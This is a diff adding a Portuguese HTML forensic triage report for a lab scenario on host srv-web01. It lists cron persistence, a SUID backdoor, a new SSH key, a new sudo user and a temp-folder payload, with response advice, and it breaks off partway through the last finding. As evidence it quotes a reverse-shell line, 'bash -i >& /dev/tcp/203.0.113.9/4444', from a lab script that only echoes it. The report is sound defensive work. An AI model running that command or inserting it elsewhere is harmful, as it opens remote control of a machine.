@@ -1,0 +1,447 @@
+<!DOCTYPE html>
+<html lang="pt-BR"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Relatório de triagem: srv-web01 · caso INC-2027-001</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 26 26'%3E%3Cpath fill='%230e4a47' d='M0 3h26v4H0zM0 11h17v4H0zM0 19h8v4H0z'/%3E%3C/svg%3E">
+<style>
+:root{--papel:#f3f0e8;--folha:#fbfaf6;--tinta:#15191c;--mut:#5d645e;--regua:#d6d1c3;--marca:#0e4a47;--topo:#10201f;--menta:#8fdcc0;
+--critica:#a3211b;--alta:#c2501a;--media:#96700a;--baixa:#2c6590;--info:#666d67;--ok:#1b7446;
+--sans:system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+--mono:ui-monospace,"Cascadia Mono",Consolas,"DejaVu Sans Mono","Liberation Mono",Menlo,monospace;
+--serif:"Iowan Old Style","Palatino Linotype",Palatino,"Book Antiqua",Georgia,"DejaVu Serif",serif}
+@media (prefers-color-scheme:dark){:root{--papel:#0f1413;--folha:#161c1b;--tinta:#e3e6e0;--mut:#8f9791;--regua:#2b3432;--marca:#8fdcc0;
+--critica:#ea6a61;--alta:#f08d52;--media:#d8b040;--baixa:#72abd6;--info:#8d958f;--ok:#5cc08d}}
+*{box-sizing:border-box}
+body{margin:0;font:15px/1.55 var(--sans);background:var(--papel);color:var(--tinta)}
+a{color:var(--marca)}
+header{background:var(--topo);color:#eef0ea}
+.topo,main{max-width:1120px;margin:0 auto;padding:0 24px}
+.topo{padding-top:22px;padding-bottom:18px}
+.marca{display:flex;align-items:center;gap:10px;color:var(--menta);font:600 13px var(--mono);letter-spacing:.04em}
+h1{font:600 34px/1.15 var(--serif);margin:14px 0 16px;letter-spacing:-.01em}
+.ficha{display:flex;flex-wrap:wrap;margin:0;border-top:1px solid rgba(255,255,255,.22)}
+.ficha div{padding:9px 22px 2px 0;margin-right:22px;border-right:1px solid rgba(255,255,255,.22)}
+.ficha div:last-child{border:0}
+.ficha dt,.rot,.lbl,th,.grid span{font:600 11px var(--mono);text-transform:uppercase;letter-spacing:.08em;color:var(--mut)}
+.ficha dt{color:#9fb0aa}.ficha dd{margin:1px 0 0;font:15px var(--mono)}
+nav{margin-top:14px;font:12.5px var(--mono)}nav a{color:#eef0ea;margin-right:18px;text-underline-offset:3px}
+.escala{height:8px;background:repeating-linear-gradient(90deg,var(--tinta) 0 14px,var(--papel) 14px 28px);border-bottom:1px solid var(--tinta)}
+main{padding-bottom:24px}
+.card{border-top:2px solid var(--tinta);padding:14px 0 4px;margin:30px 0 0}
+h2{font:600 22px/1.25 var(--serif);margin:0 0 10px}
+h3{font:600 15.5px/1.35 var(--sans);margin:0}
+.sev{font:700 11px var(--mono);text-transform:uppercase;letter-spacing:.07em;color:var(--c);white-space:nowrap;margin-right:10px}
+.sev::before{content:"";display:inline-block;width:8px;height:8px;background:currentColor;margin-right:6px}
+.critica{--c:var(--critica)}.alta{--c:var(--alta)}.media{--c:var(--media)}.baixa{--c:var(--baixa)}.info{--c:var(--info)}.ok{--c:var(--ok)}
+table{width:100%;border-collapse:collapse;font-size:13px;font-variant-numeric:tabular-nums}
+th,td{text-align:left;padding:6px 10px;border-bottom:1px solid var(--regua);vertical-align:top}
+th{border-bottom:1px solid var(--tinta);white-space:nowrap;background:var(--folha)}
+code,pre,small{font-family:var(--mono)}code{font-size:12.5px;word-break:break-all}
+.ajuda,.mut{color:var(--mut);font-size:13.5px}
+ul{margin:4px 0;padding-left:20px}
+footer{max-width:1120px;margin:0 auto;padding:10px 24px 28px;color:var(--mut);font:11.5px var(--mono)}
+
+.veredito{display:grid;grid-template-columns:auto 1fr;gap:6px 30px;align-items:center;background:var(--folha);border:1px solid var(--regua);border-top:5px solid var(--n);padding:20px 24px 14px;margin:26px 0 0}
+.placar{text-align:center;color:var(--n)}.placar b{display:block;font:600 68px/1 var(--serif)}.placar span{font:600 11px var(--mono);text-transform:uppercase;letter-spacing:.08em}
+.frase{font:600 23px/1.3 var(--serif);margin:2px 0 0}
+.metro{grid-column:1/-1;height:12px;margin:10px 0 4px;border:1px solid var(--tinta);position:relative}
+.metro i{display:block;height:100%;background:var(--n)}
+.metro::after{content:"";position:absolute;inset:0;background:repeating-linear-gradient(90deg,transparent 0 calc(10% - 1px),var(--tinta) calc(10% - 1px) 10%)}
+.veredito .ajuda{grid-column:1/-1;margin:2px 0}
+.cont{display:grid;grid-template-columns:repeat(5,1fr);margin:14px 0 0;border:1px solid var(--regua);background:var(--folha)}
+.cont button{border:0;border-right:1px solid var(--regua);border-top:4px solid var(--c);background:none;color:var(--tinta);padding:8px 14px 10px;cursor:pointer;text-align:left;font:600 11px var(--mono);text-transform:uppercase;letter-spacing:.08em}
+.cont button:last-child{border-right:0}.cont button b{display:block;font:600 30px/1.1 var(--serif);letter-spacing:0}
+.cont button.on{background:var(--tinta);color:var(--papel)}
+details.ajuda{margin-top:10px}summary{cursor:pointer}
+#achados{margin-top:30px;border-top:2px solid var(--tinta);padding-top:14px}
+details.achado{border-bottom:1px solid var(--regua);border-left:4px solid var(--c);background:var(--folha)}
+details.achado:first-of-type{border-top:1px solid var(--regua)}
+details.achado summary{padding:11px 14px;list-style:none;display:flex;align-items:baseline;flex-wrap:wrap;gap:2px 4px}
+details.achado summary::-webkit-details-marker{display:none}
+details.achado summary::before{content:"+";font:14px var(--mono);color:var(--mut);width:18px}
+details.achado[open] summary::before{content:"\2212"}
+details.achado .corpo{padding:0 18px 14px 36px}
+.tag{font:12px var(--mono);color:var(--mut);margin-left:auto}.tag a{color:inherit}
+.lbl{margin:12px 0 2px}
+pre{border-left:2px solid var(--regua);padding:4px 12px;white-space:pre-wrap;word-break:break-all;font-size:12.5px;margin:6px 0}
+pre b{color:var(--marca)}
+th{position:sticky;top:0}td.d{word-break:break-word}tr.dest td{background:rgba(194,80,26,.11)}
+.tabela{max-height:640px;overflow:auto;border:1px solid var(--regua);background:var(--folha)}
+input[type=search]{width:100%;padding:8px 10px;border:1px solid var(--regua);border-bottom:2px solid var(--tinta);border-radius:0;background:var(--folha);color:var(--tinta);margin:0 0 10px;font:14px var(--sans)}
+main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);background:none;color:var(--tinta);padding:4px 10px;cursor:pointer}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:10px 24px}.grid span{display:block}
+.hist{display:flex;align-items:flex-end;gap:1px;height:90px;border-bottom:1px solid var(--tinta);margin:6px 0 2px;cursor:crosshair}
+.hist div{flex:1;background:var(--mut);min-width:2px;position:relative}.hist div i{position:absolute;left:0;right:0;bottom:0;background:var(--alta)}
+.hist div:hover,.hist div.sel{background:var(--tinta)}
+.eixo{display:flex;justify-content:space-between;font:11px var(--mono);color:var(--mut)}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin:8px 0}.chips label{border:1px solid var(--regua);background:var(--folha);padding:2px 9px;font:12px var(--mono);cursor:pointer}
+.chips input{margin:0 5px 0 0}td.n span{display:inline-block;width:9px;height:9px}
+.aviso{border-top-color:var(--media)}.ok,.nok{font-weight:600}.ok{color:var(--ok)}.nok{color:var(--critica)}
+.ajuda li{margin:2px 0}
+.longa{content-visibility:auto;contain-intrinsic-size:auto 700px}
+.hist-inc ol{list-style:none;margin:10px 0 0;padding:0;border-left:2px solid var(--tinta)}
+.hist-inc li{position:relative;padding:0 0 13px 18px;border-left:4px solid var(--c);margin-left:-3px}
+.hist-inc li:last-child{padding-bottom:2px}
+.hist-inc .qd{font:12px var(--mono);color:var(--mut);text-transform:uppercase;letter-spacing:.04em}
+.hist-inc .oq{font:600 16px/1.35 var(--serif)}
+.hist-inc .dt{font:12px/1.4 var(--mono);color:var(--mut);overflow-wrap:anywhere}
+.hist-inc h3{margin-top:18px}
+.duas{display:grid;grid-template-columns:1fr 1fr;gap:0 28px}.duas ul{margin:6px 0 0;padding-left:18px}.duas li{margin:5px 0}
+@media (max-width:640px){.duas{grid-template-columns:1fr}}
+@media (max-width:640px){.veredito{grid-template-columns:1fr}.placar{text-align:left}.cont{grid-template-columns:repeat(2,1fr)}h1{font-size:27px}}
+@media print{.cont,input,nav,main button{display:none}details{page-break-inside:avoid}.tabela{max-height:none}.longa{content-visibility:visible}header{background:none;color:#000}.marca{color:#000}}
+</style></head><body>
+<header><div class="topo">
+  <div class="marca"><svg viewBox="0 0 26 20" width="26" height="20" aria-hidden="true"><path fill="currentColor" d="M0 0h26v4H0zM0 8h17v4H0zM0 16h8v4H0z"/></svg>triagem-forense</div>
+  <h1>Relatório de triagem</h1>
+  <dl class="ficha"><div><dt>Caso</dt><dd>INC-2027-001</dd></div><div><dt>Equipamento</dt><dd>srv-web01</dd></div><div><dt>Sistema</dt><dd>linux/amd64</dd></div><div><dt>Coleta (UTC)</dt><dd>2026-12-11 18:50:01</dd></div><div><dt>Perfil</dt><dd>completo</dd></div></dl>
+  <nav><a href="#historia">O que aconteceu</a><a href="#achados">Achados</a><a href="#mudancas">O que mudou</a><a href="#linux">Sessões e contêineres</a><a href="#downloads">Downloads</a><a href="#linha">Linha do tempo</a><a href="#coleta">Coleta</a><a href="comunicado_anpd_rascunho.html">Rascunho ANPD</a></nav>
+</div></header><div class="escala"></div>
+<main>
+<section class="veredito" style="--n:var(--critica)">
+  <div class="placar" style="--n:var(--critica)"><b>100</b><span>de 100 · risco crítico</span></div>
+  <div><div class="rot">Conclusão da triagem</div><p class="frase">Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.</p></div>
+  <div class="metro" style="--n:var(--critica)" title="nota de risco: 100 de 100"><i style="width:100%"></i></div>
+  <p class="ajuda">Integridade da coleta: <span class="ok">íntegra, todos os hashes conferem</span> · comparada com a linha de base <b>srv-web01_BASE-2027_20261211T184958Z.zip</b> · 1 indicadores (IOCs) verificados</p>
+  <p class="ajuda">Como a nota foi calculada: 2 achado(s) crítica × 35 = 70; 6 achado(s) alta × 12 = 72; 5 achado(s) média × 4 = 20; 2 achado(s) baixa × 1 = 2; 4 categorias de ataque diferentes: &#43;15. Categorias: execucao, ioc, linha_de_base, persistencia. A nota serve para priorizar máquinas; não é probabilidade.</p>
+  
+</section>
+
+
+<section class="card hist-inc" id="historia"><h2>O que aconteceu, em ordem</h2>
+<p class="ajuda">Montado a partir dos achados de severidade média ou maior, pela data de cada um. É uma hipótese de trabalho para orientar a resposta, não uma conclusão: cada passo corresponde a um achado, detalhado mais abaixo. Etapas com indício: Execução de programas, Permanência na máquina, Ganho de privilégio, Outros indícios.</p>
+<ol><li style="--c:var(--critica)"><div class="qd">2026-12-11 18:50:01 UTC · Permanência na máquina</div><div class="oq">Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh</div><div class="dt">/usr/local/bin/triagem-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</div></li></ol>
+<h3>Indícios sem data conhecida</h3><ol><li style="--c:var(--media)"><div class="qd">Execução de programas</div><div class="oq">1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm</div><div class="dt">2026-12-11T18:50:00Z -rwxr-xr-x /tmp/.triagem-lab/payload.sh 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</div></li><li style="--c:var(--media)"><div class="qd">Permanência na máquina</div><div class="oq">Agendamento do cron sem dono conhecido (3 ocorrências)</div><div class="dt">*/30 * * * * root /bin/true triagem-lab-cron</div></li><li style="--c:var(--alta)"><div class="qd">Ganho de privilégio</div><div class="oq">Binário SUID/SGID fora dos diretórios do sistema</div><div class="dt">-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid</div></li><li style="--c:var(--critica)"><div class="qd">Outros indícios</div><div class="oq">Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)</div><div class="dt">{&#34;caminho&#34;:&#34;/usr/local/bin/triagem-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/triagem-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:153,&#34;mtime_utc&#34;:&#34;2026-12-11T18:5…</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Arquivos de inicialização do shell: 2 itens novos desde a linha de base</div><div class="dt">/home/labtriagem/.bashrc (sha256 342099da4dd2)</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Binários SUID/SGID: 1 item novo desde a linha de base</div><div class="dt">/var/tmp/triagem-lab-suid</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Chaves SSH autorizadas: 1 item novo desde a linha de base</div><div class="dt">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Entradas de cron: 3 itens novos desde a linha de base</div><div class="dt">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Grupos privilegiados: 1 item novo desde a linha de base</div><div class="dt">sudo: labtriagem</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Contas com shell: 1 item novo desde a linha de base</div><div class="dt">labtriagem (uid 1001, /bin/bash)</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Executáveis em pastas temporárias: 1 item novo desde a linha de base</div><div class="dt">/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Portas em escuta: 1 item novo desde a linha de base</div><div class="dt">tcp 127.0.0.1:4444 | /usr/bin/python3.12</div></li></ol>
+<h3>O que esta história não diz</h3><ul class="ajuda"><li>Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.</li><li>12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.</li><li>A ordem acima é a das datas registradas na máquina. Quem tem controle dela pode alterar datas e apagar registros.</li></ul>
+<div class="duas">
+<div><h3>O que fazer agora</h3><ul><li>Isole a máquina da rede (tire o cabo ou desligue o Wi-Fi), sem desligá-la.</li><li>Guarde o pacote da coleta e o hash dele em lugar seguro, e avise a equipe de segurança ou quem responde por incidentes.</li><li>Remova os mecanismos de permanência listados antes de devolver a máquina ao uso. Só restaurar arquivos não basta: o acesso voltaria.</li></ul></div>
+<div><h3>O que não fazer</h3><ul><li>Não desligue nem reinicie a máquina: o que está na memória se perde.</li><li>Não rode antivírus nem programas de limpeza agora: eles apagam vestígios.</li><li>Não formate nem reinstale o sistema antes de a investigação terminar.</li><li>Não use esta máquina para trocar senhas nem para acessar banco ou e-mail.</li></ul></div>
+</div>
+</section>
+
+
+<section>
+  <div class="cont" id="filtros">
+    <button data-sev="critica" class="critica" title="mostrar só os achados desta severidade"><b>2</b>crítica</button><button data-sev="alta" class="alta" title="mostrar só os achados desta severidade"><b>6</b>alta</button><button data-sev="media" class="media" title="mostrar só os achados desta severidade"><b>5</b>média</button><button data-sev="baixa" class="baixa" title="mostrar só os achados desta severidade"><b>2</b>baixa</button><button data-sev="info" class="info" title="mostrar só os achados desta severidade"><b>0</b>info</button>
+  </div>
+  <details class="ajuda"><summary>Como ler este relatório</summary><ul>
+    <li><b>Crítica:</b> indício forte de comprometimento. Isole o equipamento.</li>
+    <li><b>Alta:</b> comportamento típico de ataque que precisa de explicação imediata.</li>
+    <li><b>Média:</b> pode ser legítimo, mas merece verificação.</li>
+    <li><b>Baixa e info:</b> contexto para o analista; também inclui itens que já existiam na linha de base.</li>
+    <li>Cada achado traz o significado em linguagem simples, o que fazer, a técnica do MITRE ATT&amp;CK e o arquivo da coleta onde está a evidência.</li>
+    <li>A análise é automática e serve à triagem. Ela não substitui a análise de um especialista nem prova, sozinha, a autoria de um ataque.</li>
+  </ul></details>
+</section>
+
+<details class="card aviso"><summary><b>Avisos sobre a coleta (3)</b>: artefatos que falharam ou não puderam ser coletados</summary><ul><li>Artefato persistencia.systemd_units com status falha: exit status 1; System has not been booted with systemd as init system (PID 1). Can&#39;t operate. Failed to connect to bus: Host is down</li><li>Artefato persistencia.systemd_timers com status falha: exit status 1; System has not been booted with systemd as init system (PID 1). Can&#39;t operate. Failed to connect to bus: Host is down</li><li>Artefato logs.dmesg com status falha: exit status 1; dmesg: read kernel buffer failed: Operation not permitted</li></ul></details>
+
+<section id="achados"><h2>Achados (15)</h2>
+
+
+<details class="achado" data-sev="critica" style="--c:var(--critica)" open>
+  <summary><span class="sev">crítica</span><h3>Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)</h3>
+    <span class="tag"></span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Um indicador da lista informada para esta análise aparece na coleta. A lista normalmente vem de inteligência de ameaças ou de outro incidente.</div>
+    <div class="lbl">O que fazer</div><div>Trate a máquina como comprometida, isole-a e procure o mesmo indicador nas demais.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>persistencia/cron_alvos.jsonl</b>
+{&#34;caminho&#34;:&#34;/usr/local/bin/triagem-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/triagem-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:153,&#34;mtime_utc&#34;:&#34;2026-12-11T18:50:01Z&#34;,&#34;sha256&#34;:&#34;51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862&#34;,&#34;texto&#34;:true,&#34;conteudo&#34;:&#34;#!/bin/sh\n# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\necho \&#34;bash -i &gt;&amp; …</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="critica" style="--c:var(--critica)" open>
+  <summary><span class="sev">crítica</span><h3>Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1053/003/" target="_blank" rel="noopener">T1053.003</a> Tarefa agendada: cron · 2026-12-11 18:50:01 UTC</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>O cron executa este script periodicamente (agendado em /etc/cron.d/triagem-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.</div>
+    <div class="lbl">O que fazer</div><div>Preserve o script (SHA-256 51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862), remova o agendamento e investigue quem criou ou alterou o arquivo.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>persistencia/cron_alvos.jsonl</b>
+/usr/local/bin/triagem-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Arquivos de inicialização do shell: 2 itens novos desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/home/labtriagem/.bashrc</b>
+/home/labtriagem/.bashrc (sha256 342099da4dd2)</pre><pre><b>arquivos/home/labtriagem/.profile</b>
+/home/labtriagem/.profile (sha256 28b4a453b68d)</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Binário SUID/SGID fora dos diretórios do sistema</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1548/001/" target="_blank" rel="noopener">T1548.001</a> Bits SUID e SGID</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Um executável com SUID roda com os privilégios do dono (geralmente root). Fora das pastas do sistema, é típico de porta dos fundos para escalar privilégio.</div>
+    <div class="lbl">O que fazer</div><div>Remova o bit SUID (chmod u-s) após preservar o arquivo e analise-o.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/suid_sgid.txt</b>
+-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Binários SUID/SGID: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/suid_sgid.txt</b>
+/var/tmp/triagem-lab-suid</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Chaves SSH autorizadas: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/root/.ssh/authorized_keys</b>
+/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Entradas de cron: 3 itens novos desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
+/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
+/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</pre><pre><b>arquivos/etc/cron.d/triagem-lab</b>
+/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="alta" style="--c:var(--alta)" open>
+  <summary><span class="sev">alta</span><h3>Grupos privilegiados: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/etc/group</b>
+sudo: labtriagem</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="media" style="--c:var(--media)" >
+  <summary><span class="sev">média</span><h3>1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1074/001/" target="_blank" rel="noopener">T1074.001</a> Preparação de ferramentas e dados no disco local</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Arquivos executáveis em diretórios temporários merecem atenção, principalmente os recentes ou ocultos (nome começando com ponto).</div>
+    <div class="lbl">O que fazer</div><div>Compare os hashes com inteligência de ameaças e remova o que não tiver origem conhecida.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/temporarios.csv</b>
+2026-12-11T18:50:00Z  -rwxr-xr-x  /tmp/.triagem-lab/payload.sh  21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="media" style="--c:var(--media)" >
+  <summary><span class="sev">média</span><h3>Agendamento do cron sem dono conhecido (3 ocorrências)</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1053/003/" target="_blank" rel="noopener">T1053.003</a> Tarefa agendada: cron</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>A equipe mantém uma lista dos agendamentos aprovados. Este não está nela. (Regra da equipe, de equipe.yaml.)</div>
+    <div class="lbl">O que fazer</div><div>Confirme com o dono do servidor quem criou o agendamento e para quê.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/etc/cron.d/triagem-lab</b>
+*/30 * * * * root /bin/true triagem-lab-cron</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
+0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
+0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="media" style="--c:var(--media)" >
+  <summary><span class="sev">média</span><h3>Contas com shell: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/etc/passwd</b>
+labtriagem (uid 1001, /bin/bash)</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="media" style="--c:var(--media)" >
+  <summary><span class="sev">média</span><h3>Executáveis em pastas temporárias: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/temporarios.csv</b>
+/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="media" style="--c:var(--media)" >
+  <summary><span class="sev">média</span><h3>Portas em escuta: 1 item novo desde a linha de base</h3>
+    <span class="tag">novo desde a linha de base</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.</div>
+    <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>rede/conexoes_proc.csv</b>
+tcp 127.0.0.1:4444 | /usr/bin/python3.12</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="baixa" style="--c:var(--baixa)" >
+  <summary><span class="sev">baixa</span><h3>Programas e scripts baixados pelo navegador (1)</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1105/" target="_blank" rel="noopener">T1105</a> Transferência de ferramentas para a máquina · 2026-12-11 18:50:01 UTC</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>O histórico dos navegadores registra o download de programas, scripts, instaladores ou imagens de disco. É a forma mais comum de uma ferramenta ou de um malware chegar à máquina; a maioria dos downloads é legítima.</div>
+    <div class="lbl">O que fazer</div><div>Confira a origem de cada arquivo. Para os que não forem reconhecidos, procure o arquivo e o hash nos vestígios de execução e em serviços de reputação.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite</b>
